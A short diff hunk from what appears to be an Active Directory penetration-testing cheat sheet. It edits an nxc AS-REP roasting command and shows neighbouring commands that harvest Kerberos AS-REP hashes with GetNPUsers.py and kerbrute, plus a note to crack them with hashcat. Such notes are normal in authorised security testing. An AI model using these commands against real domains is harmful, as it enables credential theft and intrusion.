@@ -372,7 +372,7 @@ python3 ADUserGen/AD_usernames_generator.py -u users.txt -o possible_users.txt
 GetNPUsers.py '{{DOMAIN}}'.'{{ROOTDNS}}'/ -usersfile users.txt -format hashcat -outputfile asreproast.txt
 
 # 1a. Alternative with nxc (user list with an empty password)
-nxc ldap {{RHOST}} -u users.txt -p '' --asreproast asreproast.txt
+nxc ldap {{RHOST}} -u users.txt --asreproast asreproast.txt
 
 # 1b. kerbrute: enumerate users and save AS-REP hashes
 # Note: crack the hashes with hashcat mode 18200
